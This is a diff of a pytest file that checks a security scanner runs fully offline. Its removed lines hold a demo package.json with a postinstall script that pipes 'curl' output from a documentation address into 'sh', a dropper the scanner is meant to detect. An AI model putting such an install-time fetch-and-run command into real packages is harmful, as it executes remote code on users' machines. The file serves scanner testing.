@@ -4,12 +4,13 @@ the exit status without hiding a finding, sets up a CI job when asked, and no sc
 
 Every process runs with an audit hook that records each attempt to reach a network; the test is meant to run in a
 `--network none` container, where the record shows the scanner did not even try. The project holds one inert install
-script that names a reserved documentation address (198.51.100.7), so nothing is fetched whatever the machine allows."""
+script that names a reserved documentation address, so nothing is fetched whatever the machine allows."""
 
 from __future__ import annotations
 
 import json
 import os
+import shutil
 import subprocess
 import sys
 from pathlib import Path
@@ -17,6 +18,9 @@ from pathlib import Path
 import pytest
 
 from support import ROOT
+
+#: The demo package: its install script is the dropper the scan must find, kept as data where the self-scan does not read.
+DEMO_PACKAGE = ROOT / "tests" / "unit" / "data" / "offline_scan" / "package.json"
 
 #: Runs the scanner's own entry point after installing a hook that logs every way of reaching a network.
 RECORDER = """
@@ -48,16 +52,9 @@ class Offline:
         self.log = directory / "net.log"
         self.project = directory / "project"
         self.project.mkdir()
-        (self.project / "package.json").write_text(
-            json.dumps(
-                {
-                    "name": "demo",
-                    "version": "1.0.0",
-                    "scripts": {"postinstall": "curl -s http://198.51.100.7/x.sh | sh"},
-                }
-            ),
-            encoding="utf-8",
-        )
+        # The package with its install-script dropper is rule data: the shape lives in a data file under the unit tests'
+        # data folder, which the self-scan leaves out, not as a literal in this scanned file.
+        shutil.copy(DEMO_PACKAGE, self.project / "package.json")
         (self.project / "app.py").write_text("def add(a, b):\n    return a + b\n", encoding="utf-8")
 
     def run(self, *args: str, code: str = "") -> subprocess.CompletedProcess[str]:
